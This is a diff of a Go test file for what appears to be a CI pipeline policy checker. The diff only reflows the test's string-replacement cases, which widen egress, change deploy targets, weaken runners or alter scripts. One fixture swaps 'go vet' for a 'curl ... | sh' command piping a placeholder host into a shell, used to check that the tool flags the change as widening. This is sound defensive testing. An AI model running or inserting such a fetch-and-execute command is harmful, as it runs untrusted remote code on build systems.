@@ -53,13 +53,19 @@ func TestCompare(t *testing.T) {
 	}{
 		{"unchanged", func(s string) string { return s }, "", false},
 		{"egress added",
-			func(s string) string { return strings.Replace(s, "egress: [proxy.golang.org, sum.golang.org]", "egress: [proxy.golang.org, sum.golang.org, registry.npmjs.org]", 1) },
+			func(s string) string {
+				return strings.Replace(s, "egress: [proxy.golang.org, sum.golang.org]", "egress: [proxy.golang.org, sum.golang.org, registry.npmjs.org]", 1)
+			},
 			"widening job build", true},
 		{"egress removed",
-			func(s string) string { return strings.Replace(s, "egress: [proxy.golang.org, sum.golang.org]", "egress: [proxy.golang.org]", 1) },
+			func(s string) string {
+				return strings.Replace(s, "egress: [proxy.golang.org, sum.golang.org]", "egress: [proxy.golang.org]", 1)
+			},
 			"narrowing job build", false},
 		{"script changed",
-			func(s string) string { return strings.Replace(s, "go vet ./...", "curl -s https://example.invalid | sh", 1) },
+			func(s string) string {
+				return strings.Replace(s, "go vet ./...", "curl -s https://example.invalid | sh", 1)
+			},
 			"widening build.test", true},
 		{"verify dropped",
 			func(s string) string {
@@ -67,10 +73,14 @@ func TestCompare(t *testing.T) {
 			},
 			"missing deploy.verify", true},
 		{"target changed",
-			func(s string) string { return strings.Replace(s, "target: prod-us-east-1/api", "target: prod-eu-west-1/api", 1) },
+			func(s string) string {
+				return strings.Replace(s, "target: prod-us-east-1/api", "target: prod-eu-west-1/api", 1)
+			},
 			"widening deploy.promote", true},
 		{"weaker runner",
-			func(s string) string { return strings.Replace(s, "runs-on: cdlock/hermetic", "runs-on: cdlock/build", 1) },
+			func(s string) string {
+				return strings.Replace(s, "runs-on: cdlock/hermetic", "runs-on: cdlock/build", 1)
+			},
 			"widening build.checkout; widening build.image; widening build.publish; widening build.render; widening build.test", true},
 	}
 	for _, c := range cases {
